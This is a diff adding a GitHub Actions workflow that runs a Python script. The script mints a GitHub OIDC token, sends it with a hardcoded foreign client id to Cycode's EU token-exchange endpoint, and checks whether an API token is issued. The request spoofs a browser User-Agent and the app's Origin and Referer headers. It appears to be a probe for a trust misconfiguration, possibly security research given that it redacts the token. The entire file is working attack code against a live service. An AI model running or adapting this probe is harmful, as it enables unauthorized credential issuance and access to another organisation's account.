@@ -1,0 +1,78 @@
+name: oidc-eu-once
+on:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+concurrency:
+  group: oidc-eu-once
+  cancel-in-progress: false
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Single EU probe against doll client id
+        run: |
+          cat > probe_eu_once.py <<'PY'
+          import json, os, base64, urllib.request, urllib.error, urllib.parse
+
+          CLIENT_ID = "cycsi-7aaff99e-3263-4f76-8a8c-662528b2321c"
+          URL = "https://api.eu.cycode.com/api/v1/auth/oidc/api-token"
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+
+
+          def get_github_token(audience):
+              base_url = os.environ["ACTIONS_ID_TOKEN_REQUEST_URL"]
+              url = base_url + ("&" if "?" in base_url else "?") + "audience=" + urllib.parse.quote(audience, safe="")
+              req = urllib.request.Request(url, headers={
+                  "Authorization": "Bearer " + os.environ["ACTIONS_ID_TOKEN_REQUEST_TOKEN"],
+                  "Accept": "application/json",
+                  "User-Agent": UA,
+              })
+              with urllib.request.urlopen(req, timeout=20) as r:
+                  return json.load(r)["value"]
+
+
+          def claims(tok):
+              p = tok.split(".")[1]
+              p += "=" * (-len(p) % 4)
+              return json.loads(base64.urlsafe_b64decode(p))
+
+
+          tok = get_github_token("cycode")
+          c = claims(tok)
+          keep = ("iss", "aud", "sub", "repository", "repository_owner", "ref", "workflow",
+                  "environment", "job_workflow_ref", "event_name", "actor", "repository_visibility")
+          print("CLAIMS " + json.dumps({k: c.get(k) for k in keep}))
+
+          body = json.dumps({"client_id": CLIENT_ID, "id_token": tok}).encode()
+          req = urllib.request.Request(URL, data=body, headers={
+              "User-Agent": UA,
+              "Accept": "application/json",
+              "Content-Type": "application/json",
+              "Origin": "https://app.eu.cycode.com",
+              "Referer": "https://app.eu.cycode.com/",
+          }, method="POST")
+          try:
+              with urllib.request.urlopen(req, timeout=25) as r:
+                  status, raw = r.status, r.read(8192).decode("utf-8", "replace")
+          except urllib.error.HTTPError as e:
+              status, raw = e.code, e.read(8192).decode("utf-8", "replace")
+          except Exception as e:
+              status, raw = "ERR", str(e)[:500]
+
+          print("STATUS " + str(status))
+          if status == 200:
+              try:
+                  j = json.loads(raw)
+                  token_keys = [k for k in ("token", "access_token", "api_token", "apiToken", "jwt") if k in j]
+                  if token_keys:
+                      print("SUCCESS_REDACTED keys=" + ",".join(sorted(j.keys())) + " token_keys=" + ",".join(token_keys))
+                  else:
+                      print("BODY " + raw[:500])
+              except Exception:
+                  print("BODY " + raw[:500])
+          else:
+              print("BODY " + raw[:500])
+          PY
+          python3 probe_eu_once.py
